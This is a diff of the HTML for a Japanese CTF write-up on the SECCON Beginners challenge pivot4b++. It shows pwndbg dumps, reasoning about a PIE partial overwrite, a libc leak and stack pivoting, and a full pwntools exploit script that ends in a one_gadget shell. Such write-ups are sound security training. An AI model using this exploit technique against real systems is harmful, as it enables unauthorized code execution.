-<span class="giallo-l"><span>0x7fffffffe1e0: 0x00007ffff7fc6000      0x00007fffffffe2f8</span></span></code></pre><pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>pwndbg&gt; retaddr</span></span>
+<span class="giallo-l"><span>0x7fffffffe1e0: 0x00007ffff7fc6000      0x00007fffffffe2f8</span></span></code></pre><pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>pwndbg&gt; retaddr</span></span>
 <span class="giallo-l"><span>0x7fffffffe1c8 —▸ 0x55555555522b (main+79) ◂— mov eax, 0</span></span>
 <span class="giallo-l"><span>0x7fffffffe1d8 —▸ 0x7ffff7db86b5 (__libc_start_call_main+117) ◂— mov edi, eax</span></span>
 <span class="giallo-l"><span>0x7fffffffe278 —▸ 0x7ffff7db8769 (__libc_start_main+137) ◂— mov r14, qword ptr [rip + 0x1be820]</span></span>
 <span class="giallo-l"><span>0x7fffffffe2d8 —▸ 0x5555555550a5 (_start+37) ◂— hlt </span></span></code></pre>
 <p><code>rtld_global</code>なる領域がある</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>pwndbg&gt; x/50gx 0x00007ffff7ffd000</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>pwndbg&gt; x/50gx 0x00007ffff7ffd000</span></span>
 <span class="giallo-l"><span>0x7ffff7ffd000 &lt;_rtld_global&gt;:    0x00007ffff7ffe310      0x0000000000000004</span></span>
 <span class="giallo-l"><span>0x7ffff7ffd010 &lt;_rtld_global+16&gt;: 0x00007ffff7ffe608      0x0000000000000000</span></span>
 <span class="giallo-l"><span>0x7ffff7ffd020 &lt;_rtld_global+32&gt;: 0x00007ffff7f81000      0x0000000000000000</span></span>
@@ -239,20 +263,20 @@ stack pivotingは退避されたrbpに、rspにセットしたい値を書き込
 <p>どうやら、PIEとASLRが有効でも、コード領域の下位1バイト(正確には下位12bit?)のみは固定らしい
 つまりリターンアドレスの1バイトのみを上書きして、<code>vuln</code>を再実行することができる。同時にリターンアドレスのリークも可能なので、固定の下位1バイト+リークしたリターンアドレスを組み合わせて最終的にバイナリベースを算出できる。</p>
 <p><code>vuln</code>の<code>read</code>後のスタック</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>0x7fff8f009850: 0x4242424242424242      0x00007df7b828160a</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>0x7fff8f009850: 0x4242424242424242      0x00007df7b828160a</span></span>
 <span class="giallo-l"><span>0x7fff8f009860: 0x0000000000000000      0x00007fff8f009890</span></span>
 <span class="giallo-l"><span>0x7fff8f009870: 0x00007fff8f0099a8      0x00005bf568fb71dc</span></span>
 <span class="giallo-l"><span>0x7fff8f009880: 0x00007fff8f009890      0x00005bf568fb722b</span></span></code></pre>
 <p>1回目の<code>main</code>のリターンアドレス</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>   0x00005bf568fb7221 &lt;+69&gt;:    call   0x5bf568fb7050 &lt;alarm@plt&gt;</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>   0x00005bf568fb7221 &lt;+69&gt;:    call   0x5bf568fb7050 &lt;alarm@plt&gt;</span></span>
 <span class="giallo-l"><span>   0x00005bf568fb7226 &lt;+74&gt;:    call   0x5bf568fb7179 &lt;vuln&gt;</span></span>
 <span class="giallo-l"><span>   0x00005bf568fb722b &lt;+79&gt;:    mov    eax,0x0</span></span></code></pre>
 <p>2回目</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>   0x000061d329327221 &lt;+69&gt;:    call   0x61d329327050 &lt;alarm@plt&gt;</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>   0x000061d329327221 &lt;+69&gt;:    call   0x61d329327050 &lt;alarm@plt&gt;</span></span>
 <span class="giallo-l"><span>   0x000061d329327226 &lt;+74&gt;:    call   0x61d329327179 &lt;vuln&gt;</span></span>
 <span class="giallo-l"><span>   0x000061d32932722b &lt;+79&gt;:    mov    eax,0x0</span></span></code></pre>
 <p>3回目</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>   0x000056a6d0bd9221 &lt;+69&gt;:    call   0x56a6d0bd9050 &lt;alarm@plt&gt;</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>   0x000056a6d0bd9221 &lt;+69&gt;:    call   0x56a6d0bd9050 &lt;alarm@plt&gt;</span></span>
 <span class="giallo-l"><span>   0x000056a6d0bd9226 &lt;+74&gt;:    call   0x56a6d0bd9179 &lt;vuln&gt;</span></span>
 <span class="giallo-l"><span>   0x000056a6d0bd922b &lt;+79&gt;:    mov    eax,0x0</span></span></code></pre>
 <p>そういえばバイナリベースは<code>0x1000</code>にアラインされている -&gt; ということは、下位12bitのみはかならず0になる -&gt; 下位12bitより上はページアライン的にランダムだが、下位12bitは000に固定のオフセットを足すのと同じなので、結果として下位12bitは固定になっていると分かった。</p>
@@ -262,8 +286,8 @@ stack pivotingは退避されたrbpに、rspにセットしたい値を書き込
 <li>かつ、リターンアドレスまでのデータが連続しているので、<code>printf</code>で<code>message</code>の内容としてリターンアドレスをリーク可能</li>
 </ul>
 <p>リークしたリターンアドレスの下位1バイトが掛けている(vulnの1バイトで上書きしている)が、0x2bなのは自明。リークした値を8bit左にシフトして、<code>0x2b</code>を足し合わせれば元のリターンアドレスになる。バイナリベースは、<code>call main</code>の次の命令がリターンアドレスなので、その相対オフセット<code>0x122b</code>を正規のリターンアドレスから引けば求まる。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span>retaddr</span><span style="color: #89DDFF;"> = (</span><span>data</span><span style="color: #BB9AF7;"> &lt;&lt;</span><span style="color: #FF9E64;"> 8</span><span style="color: #89DDFF;">) +</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">2b</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;">.</span><span>address</span><span style="color: #89DDFF;"> =</span><span> retaddr</span><span style="color: #89DDFF;"> -</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">122b</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span>retaddr</span><span class="z-15"> = (</span><span>data</span><span class="z-24"> &lt;&lt;</span><span class="z-33"> 8</span><span class="z-15">) +</span><span class="z-24"> 0x</span><span class="z-33">2b</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15">.</span><span>address</span><span class="z-15"> =</span><span> retaddr</span><span class="z-15"> -</span><span class="z-24"> 0x</span><span class="z-33">122b</span></span></code></pre>
 <p>次に<code>libc</code>のベースを見つけたい。バッファの容量は64バイトしかないことに注意
 <code>chall</code>ではなく、<code>chall_patched</code>だと、<code>vuln</code>の<code>ret</code>直前に、<code>rdi</code>が<code>libc</code>のシンボルのアドレスを持っていた。
 <code>*RDI  0x7ffdc76ea5e0 —▸ 0x7eabe9262050 (funlockfile) ◂— endbr64 </code></p>
@@ -276,7 +300,7 @@ stack pivotingは退避されたrbpに、rspにセットしたい値を書き込
 退避されたrbpをどうにかして適当な値にしないと行けないらしいが意味がわらない
 <code>elf.base + 0x5000 - 0x10</code>というアドレスにするらしい。
 場所的にはread/writeな箇所のように見えるが、おそらくここはコード領域っぽくない。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>pwndbg&gt; vmmap</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>pwndbg&gt; vmmap</span></span>
 <span class="giallo-l"><span>LEGEND: STACK | HEAP | CODE | DATA | WX | RODATA</span></span>
 <span class="giallo-l"><span>             Start                End Perm     Size Offset File </span></span>
 <span class="giallo-l"><span>    0x604879d4d000     0x604879d4e000 r--p     1000      0 chall_patched</span></span>
@@ -287,7 +311,7 @@ stack pivotingは退避されたrbpに、rspにセットしたい値を書き込
 <span class="giallo-l"><span>    0x726a26800000     0x726a26828000 r--p    28000      0 libc.so.6</span></span></code></pre>
 <p>結局、バイナリのベース+<code>0x5000</code>に設定してみたら再度<code>vuln</code>+18から実行されて、もう一度入力を求められた。</p>
 <p>最後に<code>one_gadget</code>する</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>0xebd3f execve(&quot;/bin/sh&quot;, rbp-0x50, [rbp-0x70])</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>0xebd3f execve(&quot;/bin/sh&quot;, rbp-0x50, [rbp-0x70])</span></span>
 <span class="giallo-l"><span>constraints:</span></span>
 <span class="giallo-l"><span>  address rbp-0x48 is writable</span></span>
 <span class="giallo-l"><span>  rax == NULL || {rax, r12, NULL} is a valid argv</span></span>
@@ -297,90 +321,111 @@ stack pivotingは退避されたrbpに、rspにセットしたい値を書き込
 <p>なぜかローカルでは動くが、コンテナでは動かなかった。
 ここで、twitterでRW領域が<code>pwninit</code>でパッチされたものと異なっておりハマっている人を発見。
 私の問題もそんな所だろうと考えて、2回目のペイロードの送信時の<code>saved-rbp</code>を上書きする値を<code>bss+0x100</code>に設定し、3回目の<code>one_gadget</code>のための<code>saved-rbp</code>を<code>bss+0x200</code>に設定しておくとうまく行った。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">file</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">./chall_patched</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>libc_file</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">./libc.so.6</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">file</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>libc</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc_file</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">#p = process(file)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">localhost</span><span style="color: #89DDFF;">&#39;, &#39;</span><span style="color: #9ECE6A;">12300</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
+<span class="giallo-l"><span class="z-25">file</span><span class="z-15"> = &#39;</span><span class="z-20">./chall_patched</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>libc_file</span><span class="z-15"> = &#39;</span><span class="z-20">./libc.so.6</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-25">file</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-25">libc_file</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i">#p = process(file)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">localhost</span><span class="z-15">&#39;, &#39;</span><span class="z-20">12300</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># calculate binary base</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendafter</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">&gt; </span><span style="color: #89DDFF;">&#39;,</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">56</span><span style="color: #89DDFF;"> +</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;\x26&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;\x26&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>data</span><span style="color: #89DDFF;"> =</span><span> p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;\n&#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">strip</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span>data</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">from_bytes</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">data</span><span style="color: #89DDFF;">,</span><span style="color: #E0AF68;"> byteorder</span><span style="color: #89DDFF;">=&#39;</span><span style="color: #9ECE6A;">little</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>retaddr</span><span style="color: #89DDFF;"> = (</span><span>data</span><span style="color: #BB9AF7;"> &lt;&lt;</span><span style="color: #FF9E64;"> 8</span><span style="color: #89DDFF;">) +</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">2b</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;">.</span><span>address</span><span style="color: #89DDFF;"> =</span><span> retaddr</span><span style="color: #89DDFF;"> -</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">122b</span></span>
-<span class="giallo-l"></span>
-<span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># second vuln, calculate libc base</span></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">48</span><span style="color: #89DDFF;"> +</span><span style="color: #7AA2F7;"> p64</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">bss</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">+</span><span style="color: #BB9AF7;">0x</span><span style="color: #FF9E64;">100</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;"> +</span><span style="color: #7AA2F7;"> p64</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">vuln</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;"> +</span><span style="color: #FF9E64;"> 18</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendafter</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">&gt; </span><span style="color: #89DDFF;">&#39;,</span><span style="color: #C0CAF5;"> payload</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;\n&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>funlockfile_leak</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">from_bytes</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recv</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">6</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">,</span><span style="color: #E0AF68;"> byteorder</span><span style="color: #89DDFF;">=&#39;</span><span style="color: #9ECE6A;">little</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>libc</span><span style="color: #89DDFF;">.</span><span>address</span><span style="color: #89DDFF;"> =</span><span> funlockfile_leak</span><span style="color: #89DDFF;"> -</span><span> libc</span><span style="color: #89DDFF;">.</span><span>sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">funlockfile</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">]</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;libc base: </span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">address</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;leak : </span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">funlockfile_leak</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i"># calculate binary base</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendafter</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">&gt; </span><span class="z-15">&#39;,</span><span class="z-24"> b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">56</span><span class="z-15"> +</span><span class="z-24"> b</span><span class="z-15">&#39;\x26&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;\x26&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>data</span><span class="z-15"> =</span><span> p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;\n&#39;</span><span class="z-18">)</span><span class="z-15">.</span><span class="z-13">strip</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span>data</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-15">.</span><span class="z-13">from_bytes</span><span class="z-18">(</span><span class="z-25">data</span><span class="z-15">,</span><span class="z-29"> byteorder</span><span class="z-15">=&#39;</span><span class="z-20">little</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>retaddr</span><span class="z-15"> = (</span><span>data</span><span class="z-24"> &lt;&lt;</span><span class="z-33"> 8</span><span class="z-15">) +</span><span class="z-24"> 0x</span><span class="z-33">2b</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15">.</span><span>address</span><span class="z-15"> =</span><span> retaddr</span><span class="z-15"> -</span><span class="z-24"> 0x</span><span class="z-33">122b</span></span>
 <span class="giallo-l"></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># third vuln, begin fron vuln+18</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># overwrite saved-rbp for one_gadget, then jump to the address of one_gadget</span></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">48</span><span style="color: #89DDFF;"> +</span><span style="color: #7AA2F7;"> p64</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">bss</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">+</span><span style="color: #BB9AF7;">0x</span><span style="color: #FF9E64;">200</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;"> +</span><span style="color: #7AA2F7;"> p64</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">address</span><span style="color: #89DDFF;"> +</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">ebd3f</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendafter</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">&gt; </span><span style="color: #89DDFF;">&#39;,</span><span style="color: #C0CAF5;"> payload</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">interactive</span><span style="color: #9ABDF5;">()</span></span></code></pre><h2 id="zui-hou-ni">最後に</h2>
+<span class="giallo-l"><span class="z-5 z-i"># second vuln, calculate libc base</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span class="z-24"> b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">48</span><span class="z-15"> +</span><span class="z-13"> p64</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-13">bss</span><span class="z-18">()</span><span class="z-15">+</span><span class="z-24">0x</span><span class="z-33">100</span><span class="z-18">)</span><span class="z-15"> +</span><span class="z-13"> p64</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-25">sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">vuln</span><span class="z-15">&#39;</span><span class="z-18">]</span><span class="z-15"> +</span><span class="z-33"> 18</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendafter</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">&gt; </span><span class="z-15">&#39;,</span><span class="z-25"> payload</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;\n&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>funlockfile_leak</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-15">.</span><span class="z-13">from_bytes</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recv</span><span class="z-18">(</span><span class="z-33">6</span><span class="z-18">)</span><span class="z-15">,</span><span class="z-29"> byteorder</span><span class="z-15">=&#39;</span><span class="z-20">little</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-15">.</span><span>address</span><span class="z-15"> =</span><span> funlockfile_leak</span><span class="z-15"> -</span><span> libc</span><span class="z-15">.</span><span>sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">funlockfile</span><span class="z-15">&#39;</span><span class="z-18">]</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;libc base: </span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">libc</span><span class="z-15">.</span><span class="z-25">address</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;leak : </span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">funlockfile_leak</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span class="z-5 z-i"># third vuln, begin fron vuln+18</span></span>
+<span class="giallo-l"><span class="z-5 z-i"># overwrite saved-rbp for one_gadget, then jump to the address of one_gadget</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span class="z-24"> b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">48</span><span class="z-15"> +</span><span class="z-13"> p64</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-13">bss</span><span class="z-18">()</span><span class="z-15">+</span><span class="z-24">0x</span><span class="z-33">200</span><span class="z-18">)</span><span class="z-15"> +</span><span class="z-13"> p64</span><span class="z-18">(</span><span class="z-25">libc</span><span class="z-15">.</span><span class="z-25">address</span><span class="z-15"> +</span><span class="z-24"> 0x</span><span class="z-33">ebd3f</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendafter</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">&gt; </span><span class="z-15">&#39;,</span><span class="z-25"> payload</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">interactive</span><span class="z-18">()</span></span></code></pre><h2 id="zui-hou-ni">最後に</h2>
 <p>正直<code>pivot4b++</code>がなぜこのコードで解けるのかを詳細に理解していない。<br />
 去年のSECCON Beginnersのwriteupを見返してみたが、去年よりは成長していると実感した。<br />
 去年はROPとか一ミリも分からなかったし、pwntoolsとかも使っていなかった。<br />
 今年の目標はStack-basedなexploitの強化と、Heap-basedなexploitの学習を目指したい。</p>
 
+        </section>
+        
+        
+
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+        </article>
+</main>
+
+<span id="copy-success" class="hidden">
+        コピーしました！
+    </span>
+    <span id="copy-init" class="hidden">
+        コードをクリップボードにコピー
+    </span>
+    <script defer src="https://figaro-san.github.io/js/copyCodeToClipboard.min.js"></script>
+    </div>
+    <footer>
+    <section>
+        <nav class="socials nav-navs">
+        </nav>
+
+        
+        <nav class="nav-navs">
+        </nav>
+
+        <div class="credits">
+            
+
+            <small>
+                
+                Powered by
+                <a rel=""  href="https://www.getzola.org">Zola</a>
+                と
+                <a rel=""  href="https://github.com/welpo/tabi">tabi</a>
+
+                </small>
         </div>
+    </section>
 
-        
-            <div class="pagination">
-                <div class="pagination__title">
-                    <span class="pagination__title-h">Thanks for reading! Read other posts?</span>
-                    <hr />
-                </div>
-                <div class="pagination__buttons">
-                        <span class="button previous">
-                            <a href="https://figaro-san.github.io/gpn-ctf-2025/">
-                                <span class="button__icon">←</span>&nbsp;
-                                <span class="button__text">GPN CTF 2025 Writeup</span>
-                            </a>
-                        </span>
-                    
-                    
-                        <span class="button next">
-                            <a href="https://figaro-san.github.io/c2c-ctf-2025-finals/">
-                                <span class="button__text">C2C CTF Finals 2025 in Boston</span>&nbsp;
-                                <span class="button__icon">→</span>
-                            </a>
-                        </span>
-                    </div>
-            </div>
-        
-    </div>
-
-    </div>
-
-    
-    <footer class="footer">
-        <div class="footer__inner">
-                <div class="copyright">
-                        <span>© 
-    2026
- Powered by <a href="https://www.getzola.org/">Zola</a></span>
-                    <span class="copyright-theme">
-                        <span class="copyright-theme-sep">:: </span>
-                        Theme: <a href="https://github.com/pawroman/zola-theme-terminimal/">Terminimal</a> by pawroman
-                    </span>
-                </div>
-            </div>
     </footer>
-    
 
-</div>
+
+    
+    
 </body>
 
 </html>
